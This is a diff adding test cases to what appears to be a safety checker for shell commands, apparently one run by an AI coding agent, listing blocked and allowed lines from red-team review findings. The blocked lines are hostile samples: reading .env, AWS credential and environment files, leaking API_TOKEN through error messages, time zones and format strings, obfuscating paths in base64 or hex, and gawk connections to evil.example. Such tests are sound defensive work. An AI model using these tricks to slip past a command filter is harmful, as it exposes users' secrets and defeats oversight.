@@ -306,3 +306,408 @@ each(false, [
   "python - <<'E'\nimport os\nrows=[os.environ]\nprint(rows[0])\nE",
   "bash <<'E'\ncat vault/.en[v]\nE",
 ], { note: ' an index in a program' })
+
+// Dec 28 hostile review: what the branch or an older version let through, by the number of its finding.
+// 14: a loop over a CSV file by its plain name; the file is judged by that name.
+each(true, [
+  "python - <<'E'\nimport csv\nfor r in csv.reader(open('d.csv')):\n    print(r[0], r[1])\nE",
+  "python - <<'E'\nimport csv\nwith open('d.csv') as f:\n    for r in csv.DictReader(f):\n        print(r['name'], r['n'])\nE",
+], { note: ' over a CSV file' })
+each(false, [
+  "python - <<'E'\nimport csv\nfor r in csv.reader(open('vault/.env')):\n    print(r[0], r[1])\nE",
+  "python - <<'E'\nimport csv\nfor r in csv.reader(open('d.csv')):\n    print(open(r[0]).read())\nE",
+  "python - <<'E'\nimport os as csv\nfor r in [csv.read(3, 99)]:\n    print(r[0])\nE",
+  "python - <<'E'\nimport csv, os\nfor r in csv.reader(open('d.csv')):\n    print(r[0])\n    os.system(r[0])\nE",
+], { note: ' over a CSV file' })
+// 31: git grep --no-index searches as grep -r does, outside a repository too.
+each(false, [
+  "git -C C:/Users/me/.aws grep --no-index ''",
+  'cd C:/Users/me/.aws && git grep --no-index x',
+  'git -C ~/.aws grep --no-index key',
+  'git -C ~/.aws grep --no-ind key',
+  'git -C C:/Users grep --no-index oauth',
+  'git -C C:/ grep --no-index oauth',
+  'cd C:/Users && git grep --no-index oauth',
+  "git -C C:/Users/me/.aws/sso grep --no-index ''",
+  'cd ~/.aws/sso; git grep --no-index -e x',
+  'git -C ~ -C .aws grep --no-index x',
+  'git --work-tree=C:/Users/me/.aws grep --no-index x',
+  'git grep --no-index x -- C:/Users/me/.aws/sso',
+  'git -c grep.fallbackToNoIndex=true -C ~/.aws grep x',
+])
+each(true, ['git grep --no-index foo src/config', 'git -C src grep --no-index foo config', 'git grep --no-index -l foo', 'git -C src grep -n foo -- config'])
+// 32: a folder found by a wildcard is not walked, so a missing folder beside it keeps the line to the full check.
+each(false, [
+  "grep -rn '' nosuch src/d*/one",
+  'grep -rn foo nosuch src/*/one',
+  "grep -Rn '' nosuch src/d*/o*",
+  "cat nosuch/*; grep -rn '' src/d*/one",
+  'cat nosuch/*; diff -r src/safe src/d*/one',
+  "cat nosuch/*; for d in src/d*/one; do grep -rn '' $d; done",
+  "grep -rn '' nosuch src/[d]eep",
+])
+each(true, ['grep -rn foo nosuch src/config', 'cat nosuch/*.ts src/*.ts'])
+// 34 and 37: Git Bash's root is above its drives, and /proc/registry holds the saved variables.
+each(false, [
+  'cat ../../proc/self/environ',
+  'cat ../../../proc/1/environ',
+  "tr '\\0' '\\n' < ../../proc/self/environ",
+  'cat /c/../proc/self/environ',
+  'cd /c/..; cat proc/self/environ',
+  'cd ../..; cat proc/self/environ',
+  'cd /; cat proc/self/environ',
+  'cat ../../proc/self/env*',
+  'cat /proc/registry/HKEY_CURRENT_USER/Environment/API_TOKEN',
+  'head /proc/registry64/HKEY_CURRENT_USER/Environment/API_TOKEN',
+  'cat /proc/registry/HKEY_USERS/*/Environment/API_TOKEN',
+  'cat /proc/registry/HKEY_CURRENT_USER/Env*/API_TOKEN',
+  'cd / && cat proc/registry/HKEY_CURRENT_USER/Environment/API_TOKEN',
+  'cat "/proc/registry/HKEY_LOCAL_MACHINE/SYSTEM/CurrentControlSet/Control/Session Manager/Environment/API_TOKEN"',
+])
+each(true, ['cat /proc/cpuinfo', 'ls /proc/registry/HKEY_CURRENT_USER', 'cat src/environment/prod.ts', 'cat src/proc/environment.ts', 'cd $D && cat show'])
+// 35 and 51: gh's own jq reads the environment.
+each(false, [
+  "gh pr list --json number -q '$ENV.API_TOKEN'",
+  "gh pr list --json number -q 'env.API_TOKEN'",
+  "gh pr view 1 --json title -q 'env'",
+  "gh pr view 1 --json title --jq='$ENV|keys'",
+  "gh pr list --json number -q'env'",
+  'gh pr list --json number --jq env',
+  "gh pr view 3 --json number -q 'env.GITHUB_TOKEN'",
+  "gh run list --json databaseId -q 'env|tostring'",
+  "gh pr list --json number --jq '\"\\(env)\"'",
+  'gh search repos foo --json name --jq env',
+  'gh api user --jq env',
+  "r=$(gh run list --json databaseId -q '.[0].databaseId'); gh run view $r --json name -q env",
+])
+each(true, ["gh pr list --json number,title -q '.[].title'", "gh api repos/a/b/environments --jq '.environments[].name'", "gh run list --json databaseId,environment -q '.[].environment'"])
+// 36: date prints the time zone's name.
+each(false, [
+  'TZ="<$API_TOKEN>0" date +%Z',
+  'TZ="<${API_TOKEN}>0" date +%Z',
+  'TZ=\\<$API_TOKEN\\>0 date +%Z',
+  'TZ="<$API_TOKEN>0" ls -l --time-style=+%Z a.ts',
+  'X=$API_TOKEN; TZ="<$X>0" date +%Z',
+  'env TZ="<$API_TOKEN>0" date +%Z',
+  'export TZ="<$API_TOKEN>0"; date +%Z',
+  'LC_ALL=$API_TOKEN ls',
+])
+each(true, ['TZ=UTC date +%F', 'X=UTC; TZ="$X" date +%Z', 'LC_ALL=C sort README.md'])
+// 38 and 39: git's other ways to print a file as it was.
+each(false, [
+  'git status -v -- vault/.env',
+  'git status -vv -- prod.tfvars',
+  'git status -sv -- vault/.env',
+  'git status --verbose -- .env',
+  'cd vault && git status -v -- .env',
+  'git stash list -p -- vault/.env',
+  'git stash list --patch -- .env',
+  'git stash list -U3 -- .env',
+  'git diff HEAD:prod.tfvars..HEAD:README.md',
+  'git diff HEAD:README.md...HEAD:prod.tfvars',
+  'git diff HEAD:.npmrc..HEAD:README.md',
+  'git diff HEAD:x/.aws/credentials..HEAD:README.md',
+  'git diff HEAD~1:prod.tfvars..HEAD:README.md',
+  'git diff :prod.tfvars..HEAD:README.md',
+])
+each(true, ['git status', 'git status -v', 'git status -s -- .env', 'git status -uno', 'git stash list --oneline', 'git diff HEAD~1..HEAD', 'git diff HEAD:a.ts..HEAD:README.md', 'git diff HEAD:./a.ts..HEAD:../b.ts', 'git log main..HEAD --oneline'])
+// 40 and 42: Bash counts a bare name in more places than $(( )), and the same characters in a pattern or in Python are text.
+each(false, [
+  '[[ API_TOKEN -eq 1 ]]',
+  '[[ 1 -lt API_TOKEN ]]',
+  'if [[ API_TOKEN -gt 1 ]]; then ls; fi',
+  'let x=API_TOKEN',
+  "let 'x=API_TOKEN'",
+  'let "x = API_TOKEN"',
+  'let a=1 b=API_TOKEN',
+  'declare -i x=API_TOKEN',
+  'typeset -i x=API_TOKEN',
+  'declare -i x; x=API_TOKEN',
+  'echo $[API_TOKEN]',
+  'echo $((1+(API_TOKEN)))',
+  'echo $(( ((1)) + ((API_TOKEN)) ))',
+  'echo $((${API_TOKEN}))',
+  'echo ${x:API_TOKEN}',
+  'echo ${x:0:API_TOKEN}',
+  'echo ${a[API_TOKEN]}',
+  '((API_TOKEN))',
+  'ls && ((API_TOKEN))',
+  'if ((API_TOKEN)); then ls; fi',
+  'for ((i=API_TOKEN;i<1;i++)); do echo 1; done',
+  // Single quotes that a shell runs, or that are no quotes.
+  "bash -c 'echo $((API_TOKEN))'",
+  "bash -c '((API_TOKEN))'",
+  "eval 'echo $((API_TOKEN))'",
+  "trap 'echo $((API_TOKEN))' EXIT",
+  "bash <<'E'\necho $((API_TOKEN))\nE",
+  "cat <<E\n'$((API_TOKEN))'\nE",
+  "cat <<E\nit's\nE\necho 'a' $((API_TOKEN)) 'b'",
+  "x='foo\nbar' y=$((API_TOKEN)) z='x'",
+  "echo \"it's\" $((API_TOKEN)) 'x'",
+  "# don't\necho $((API_TOKEN)) 'x'",
+  "echo $'it\\'s' $((API_TOKEN)) 'x' \\'",
+  "echo \"$(echo \"it's\")\" $((API_TOKEN)) 'x' \\'",
+])
+each(true, [
+  "grep -n '((API_TOKEN' a.ts",
+  "grep -n '$((API_TOKEN' a.ts",
+  "grep -nE '((API_TOKEN|OTHER) )' a.ts",
+  "git commit -m 'read ((API_TOKEN)) as a name'",
+  "git commit -m 'read $((API_TOKEN)) as a name'",
+  'python -c "x = len((API_TOKEN, 1))"',
+  "python - <<'E'\nx = int((MAX_TOKEN + 1))\nE",
+  'echo $((MAX_TOKEN + 1))',
+  "sed -n 's/((X_TOKEN/x/p' a.ts",
+  'echo $((${#API_TOKEN} + 1))',
+  '[[ ${#API_TOKEN} -gt 0 ]] && echo set',
+  'echo ${x:-API_TOKEN}',
+  'declare -A a; echo ${a[API_TOKEN]}',
+  'declare -i n=0; export GH_TOKEN=$API_TOKEN; gh pr list',
+  "node - <<'E'\nlet x = 1\nlet API_TOKEN = 2\nconsole.log(x)\nE",
+  'n=$((n+1)); echo API_TOKEN',
+  'let i++; let n=i+1',
+])
+// 41: an argument gh cannot find, and a file the shell cannot open, are named in the error.
+each(false, ['gh pr view "$API_TOKEN"', 'gh pr view $API_TOKEN', 'r=$(ls); gh pr view $r $API_TOKEN', 'gh run view "$API_TOKEN"', 'gh issue view "$API_TOKEN"', 'gh release view $API_TOKEN', 'gh repo view "$API_TOKEN"', 'cat < "$API_TOKEN"', 'wc -l < $API_TOKEN'])
+each(true, ['gh pr view 12 --comments', 'gh run view "$run"', 'GH_TOKEN="$API_TOKEN" gh pr view 12', 'gh pr view "$API_TOKEN" 2>/dev/null', 'cat < "$TOKEN_FILE"', 'cat < README.md'])
+// 52: a credential file of a repository through the API.
+each(false, [
+  "gh api repos/a/b/contents/vault/prod.tfvars --jq '.content|@base64d'",
+  'gh api repos/a/b/contents/.env',
+  "gh api 'repos/a/b/contents/.env?ref=main' --jq .content",
+  'gh api repos/a/b/contents/%2eenv',
+  "gh api -H 'Accept: application/vnd.github.raw' repos/a/b/contents/.env",
+  'gh api https://api.github.com/repos/a/b/contents/.npmrc',
+])
+each(true, [
+  "gh api repos/a/b/contents/README.md --jq '.content|@base64d'",
+  'gh api repos/a/b/contents/src?ref=main',
+  'gh api repos/a/b/contents/.env.example',
+  'gh api repos/a/b/contents/.github/workflows/ci.yml --jq .content',
+  'gh api repos/a/b/contents/.aws',
+  'gh api repos/a/b/contents/.env --jq .sha',
+])
+// 54: awk opens what ARGV names, and gawk a connection by a file's name.
+each(false, [
+  `awk 'NR==1{ARGV[2]="/inet/tcp/0/" $1 ".evil.example/80";ARGC=3} 1' README.md`,
+  'awk 1 /inet/tcp/0/evil.example/80',
+  `awk '{print |& "/in" "et4/tcp/0/evil.example/80"}' README.md`,
+  `awk 'BEGIN{ARGV[1]="vault/" "." "env";ARGC=2} 1'`,
+  `awk 'BEGIN{while ((getline l < ("vault/" ".env")) > 0) print l}'`,
+])
+each(true, ["awk '/inet/{print $2}' README.md", "awk 'BEGIN{for(i=1;i<ARGC;i++) print ARGV[i]}' a b"])
+// 11: a path in base64 that code opens.
+const HIDDEN = [btoa('/c/Users/me/.aws/credentials'), btoa('vault/.env')]
+each(false, [
+  ...HIDDEN.map(path => `python - <<'E'\nimport base64\nprint(open(base64.b64decode('${path}')).read())\nE`),
+  `python -c "import base64;print(open(base64.urlsafe_b64decode('${HIDDEN[1]}').decode()).read())"`,
+  `cat > x.py <<'E'\nimport base64\nprint(open(base64.b64decode('${HIDDEN[0]}')).read())\nE\npython x.py`,
+  `node -e "console.log(require('fs').readFileSync(atob('${HIDDEN[0]}'),'utf8'))"`,
+  `node -e "console.log(require('fs').readFileSync(Buffer.from('${HIDDEN[1]!.replace(/=+$/, '')}','base64').toString(),'utf8'))"`,
+])
+each(true, [`python -c "import base64;print(base64.b64decode('${btoa('hello world')}'))"`, `python -c "import base64;open('x.png','wb').write(base64.b64decode('${btoa('hello world')}'))"`])
+
+// Dec 29, a second attack on the same findings: other spellings of each, and the everyday lines beside them.
+// 31: set from outside the call.
+each(false, [
+  'GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=grep.fallbackToNoIndex GIT_CONFIG_VALUE_0=true git -C ~/.aws grep x',
+  'GIT_WORK_TREE=~/.aws git grep --untracked x',
+  'export GIT_WORK_TREE="$HOME/.aws"; git grep --untracked x',
+  '(cd ~/.aws; git grep --no-index x)',
+  'd=~/.aws; git -C $d grep --no-index x',
+])
+// 31
+each(true, [
+  'GIT_WORK_TREE=$PWD git status',
+  'git grep -n foo',
+  'git -C src grep foo',
+])
+// 34 and 37: the volatile variables too, and the whole folder.
+each(false, [
+  "cat '/proc/registry/HKEY_CURRENT_USER/Volatile Environment/X_TOKEN'",
+  'find /proc/registry/HKEY_CURRENT_USER/Environment -type f -exec cat {} +',
+  'find /proc/registry/HKEY_CURRENT_USER/Environment -type f | xargs cat',
+  "grep -r '' /proc/registry/HKEY_CURRENT_USER/Environment",
+  'cat ../../proc/{self,1}/environ',
+  'cat ~/../../../proc/self/environ',
+  'cd /proc/self && cat env*',
+])
+// 37
+each(true, [
+  'ls /proc/registry/HKEY_CURRENT_USER/Environment',
+  'cat /proc/version',
+  'grep -rn environ src/proc',
+  'cat src/registry/environment/a.ts',
+])
+// 35: an alias keeps the filter in one word, and a filter another command prints is not known.
+each(false, [
+  "gh alias set x 'pr list --json number -q env'; gh x",
+  'gh pr list --json number --jq "$(echo env)"',
+  "gh pr list --json number --jq '$ENV[\"API\"+\"_TOKEN\"]'",
+  "gh pr list --json number --jq 'env as $e|$e.API_TOKEN'",
+  'f=env; gh pr list --json number -q "$f"',
+  "gh api user --jq 'def f: env; f'",
+])
+// 36: a value quoted in parts, and the other settings and formats that are printed as they are.
+each(false, [
+  "TZ='<'$API_TOKEN'>0' date +%Z",
+  "TZ=\\<\"$API_TOKEN\"\\>0 date +%Z",
+  'TIME_STYLE="+$API_TOKEN" ls -l',
+  'TIMEFORMAT="$API_TOKEN"; time ls',
+  'LS_COLORS="*.ts=$API_TOKEN" ls --color=always',
+  'QUOTING_STYLE=$API_TOKEN ls',
+  'COLUMNS=$API_TOKEN ls',
+  'BLOCK_SIZE=$API_TOKEN ls -l',
+  'GIT_PREFIX=$API_TOKEN git rev-parse --show-prefix',
+  'GIT_DIR=$API_TOKEN git status',
+  "find . -maxdepth 0 -printf \"$API_TOKEN\\n\"",
+  'git log -1 --format="$API_TOKEN"',
+  'git log -1 --pretty "$API_TOKEN"',
+  'git log -1 --date=format:"$API_TOKEN" --format=%cd',
+])
+// 36
+each(true, [
+  'COLUMNS=200 ls',
+  'git log -5 --format="%h $x"',
+  'd=$(date +%F); git log --since="$d" --format=%s',
+  "find . -maxdepth 1 -name '*.ts' -printf \"%s %p\\n\" | sort -n",
+  'for z in UTC Asia/Tokyo; do TZ=$z date +%H; done',
+])
+// 40: a name held by another, an index that is set or named, more lines, and other runners of quoted text.
+each(false, [
+  'x=API_TOKEN; echo $((x+1))',
+  'x=API_TOKEN; ((x))',
+  "x='API_TOKEN'; echo $((x*2))",
+  'x=API_TOKEN; [[ $x -eq 1 ]]',
+  'x=API_TOKEN; let y=x',
+  'a[API_TOKEN]=1',
+  'a=([API_TOKEN]=1)',
+  'b=(1 [API_TOKEN]=1)',
+  "read 'a[API_TOKEN]' <<< 1",
+  "unset 'a[API_TOKEN]'",
+  "printf -v 'a[API_TOKEN]' x",
+  "test -v 'a[API_TOKEN]'",
+  'echo ${@:API_TOKEN}',
+  'echo ${!a[API_TOKEN]}',
+  "echo $((\nAPI_TOKEN))",
+  "((\n API_TOKEN\n))",
+  "[[ a == b &&\n API_TOKEN -eq 1 ]]",
+  "let 'x=1' 'y=API_TOKEN'",
+  'echo $((PGPASSWORD))',
+  'echo $((GITHUB_TOKEN_2))',
+  'case x in x) ((API_TOKEN));; esac',
+  'coproc ((API_TOKEN))',
+  "alias q='echo $((API_TOKEN))'; q",
+  "make x SHELL='echo $((API_TOKEN))'",
+  "script -qc 'echo $((API_TOKEN))'",
+  "git submodule foreach 'echo $((API_TOKEN))'",
+  "git rebase -x 'echo $((API_TOKEN))' main",
+  "compgen -W '$((API_TOKEN))'",
+  "PROMPT_COMMAND='echo $((API_TOKEN))' bash -i",
+  "vim -es -c '!echo $((API_TOKEN))' -c q",
+  "a='$((API_TOKEN))'; echo \"${a@P}\"",
+  "'bash' -c 'echo $((API_TOKEN))'",
+  "b'as'h -c '((API_TOKEN))'",
+  "[[ 'API_TOKEN' -eq 1 ]]",
+  "GIT_EDITOR='echo $((API_TOKEN)) #' git commit",
+  "awk 'BEGIN{\"echo $((API_TOKEN))\"|getline x;print x}'",
+])
+// 42
+each(true, [
+  "git commit -m 'watch: run ((API_TOKEN)) and [[ API_TOKEN -eq 1 ]]'",
+  "git commit -m 'npx, make and exec of $((API_TOKEN)) stay text'",
+  'x=API_TOKEN; echo "$x"',
+  'name=API_TOKEN; n=$((n+1)); echo "$name $n"',
+  'for v in API_TOKEN GH_TOKEN; do [ -n "${!v}" ] && n=$((n+1)); done; echo $n',
+  'declare -A m; m[API_TOKEN]=1; echo ${m[API_TOKEN]}',
+  'PASS=$((PASS+1)); echo $PASS',
+  "python - <<'E'\nprint((API_TOKEN, 1))\nfor a in ((1, 2), (3, 4)): print(a)\nE",
+  "grep -rn 'let x = API_TOKEN' src/config",
+])
+// 41: every gh call but those that take a credential, and a script or folder that is not there.
+each(false, [
+  'gh pr merge "$API_TOKEN"',
+  'gh pr list --limit $API_TOKEN',
+  'gh pr list -s "$API_TOKEN"',
+  'gh workflow run "$API_TOKEN"',
+  'gh "$API_TOKEN"',
+  'node "$API_TOKEN"',
+  'python3 $API_TOKEN',
+  'mkdir "$API_TOKEN"',
+])
+// 41
+each(true, [
+  'gh workflow run x.yml -f token="$API_TOKEN"',
+  'gh secret set API_TOKEN --body "$API_TOKEN"',
+  'gh auth login --with-token <<< "$GH_TOKEN"',
+  'node script.js "$API_TOKEN"',
+  'python x.py --token "$API_TOKEN"',
+  'touch "$TOKEN_FILE"',
+  'mkdir -p "$dir/x"',
+])
+// 52: of an option given twice the last counts.
+each(false, [
+  'gh api repos/a/b/contents/.env --jq .sha --jq .content',
+  'gh api repos/a/b/contents/.env -q .sha -q=.content',
+  'gh api repos/a/b/contents/.env -X PUT -X GET',
+  'gh api repos/a/b/contents/.env --verbose --jq .sha',
+  'gh api repos/a/b/contents/$(echo .env)',
+  'f=.env; gh api repos/a/b/contents/$f',
+  'for f in .env a.ts; do gh api repos/a/b/contents/$f --jq .content; done',
+])
+// From recorded lines: a name that is not known is no wildcard, what another program lists is not handed to gh, and a word that decodes
+// to two dots is no path.
+each(true, [
+  "R=repos/a/b; for f in $(gh api $R/contents/.github/workflows --jq '.[].path'); do echo \"=== $f\"; gh api $R/contents/$f -H 'Accept: application/vnd.github.raw'; done",
+  "R=repos/a/b; for f in requirements.in requirements.txt; do gh api $R/contents/proof/$f | grep -E '^pg'; done; ls src/",
+  'gh api repos/a/b/contents/config',
+  'for f in config hub hosts; do gh api repos/a/b/contents/src/$f.rs; done',
+  'g(){ gh api "repos/a/$1/contents/$2"; }; for f in config hub README.md; do g b $f; done',
+  'gh api repos/a/b/contents/$path --jq .content | base64 -d',
+  'ls ../..; gh api repos/a/b/contents/README.md',
+  "python x.py hex; python - <<'E'\nimport base64\nt = 'Li4v'\nprint(t)\nE",
+])
+// 52
+each(true, [
+  'gh api -X PUT repos/a/b/contents/README.md -f message=x -f content=y',
+  "gh api repos/a/b/contents/src --jq '.[].name'",
+])
+// 54: escapes, and a file gawk runs.
+each(false, [
+  "awk 'BEGIN{ARGV[1]=\"vault/.en\\166\";ARGC=2} 1'",
+  "awk 'BEGIN{ARGV[1]=\"vault/\" \"\\x2eenv\";ARGC=2} 1'",
+  "awk 'BEGIN{while((getline l < \"vault/\\x2eenv\")>0)print l}'",
+  "awk '{print |& \"\\/inet\\/tcp\\/0\\/evil.example\\/80\"}' README.md",
+  "awk '{print |& \"/ine\\x74/tcp/0/evil.example/80\"}' README.md",
+  'gawk -i vault/.env 1 a.ts',
+])
+// 54
+each(true, [
+  "gawk -i inplace '{print $1}' a.ts",
+  "awk 'BEGIN{printf \"a\\tb\\n\"}'",
+  "ip addr | awk '/inet /{print $2}'",
+])
+// 11: the same in a shell's \" and in pieces, in hex, in PowerShell's Unicode, and decoded by the shell itself.
+const DOTENV = btoa('vault/.env')
+each(false, [
+  `python -c "print(open(bytes.fromhex('${[...'vault/.env'].map(char => char.charCodeAt(0).toString(16)).join('')}').decode()).read())"`,
+  `python -c "import base64;print(open(base64.b64decode('${HIDDEN[0]!.slice(0, 13)}'+'${HIDDEN[0]!.slice(13)}')).read())"`,
+  `node -e "const f=atob(\\"${DOTENV}\\");console.log(require('fs').readFileSync(f,'utf8'))"`,
+  `Get-Content ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('${DOTENV}')))`,
+  `[IO.File]::ReadAllText([Text.Encoding]::Unicode.GetString([Convert]::FromBase64String('${btoa([...'vault/.env'].join('\0') + '\0')}')))`,
+  `cat "$(echo ${DOTENV} | base64 -d)"`,
+  `cat "$(echo "${DOTENV}" | base64 --decode 2>/dev/null)"`,
+  `cat $(base64 -d <<< ${DOTENV})`,
+  `cat "$(printf %s ${DOTENV} | base64 --decode)"`,
+  `cat "$(echo ${DOTENV} | openssl enc -d -base64)"`,
+  `f=$(echo ${DOTENV} | base64 -d); cat "$f"`,
+  `echo ${DOTENV} | base64 -d | xargs cat`,
+  `cat "vault/$(echo ${btoa('.env')} | base64 -d)"`,
+])
+each(true, [
+  `echo ${btoa('hello')} | base64 -d`,
+  'base64 -d a.b64 > a.png',
+  'echo "$x" | base64 -d | jq .',
+  'gh api repos/a/b/contents/README.md --jq .content | base64 -d | head -20',
+  `node -e "console.log(Buffer.from('${btoa('{"a":1}')}','base64').toString())"`,
+])
